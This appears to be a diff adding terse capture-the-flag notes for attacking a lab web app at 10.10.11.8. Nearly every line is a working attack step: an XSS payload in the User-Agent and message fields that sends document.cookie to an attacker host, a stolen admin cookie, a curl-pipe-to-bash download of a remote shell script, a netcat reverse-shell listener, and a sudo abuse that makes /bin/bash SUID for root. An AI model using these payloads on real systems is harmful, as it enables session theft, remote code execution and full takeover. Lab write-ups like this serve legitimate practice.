@@ -1,0 +1,13 @@
+http://10.10.11.8:5000/support
+burp:
+user-agent: <img src=x onerror=fetch('http://10.10.14.154:8001/'+document.cookie);>
+message: <img src=x onerror=fetch('http://10.10.14.154:8001/'+document.cookie);>
+
+cookie: is_admin=ImFkbWluIg.dmzDkZNEm6CK0oyL1fbM-SnXpH0
+http://10.10.11.8:5000/dashboard/
+$ curl http://10.10.14.154/shell.sh|bash
+$ nc -lvnp 4554
+dvir$ echo "chmod u+s /bin/bash" > initdb.sh
+dvir$ chmod +x initdb.sh
+dvir$ sudo /usr/bin/syscheck
+dvir$ /bin/bash -p
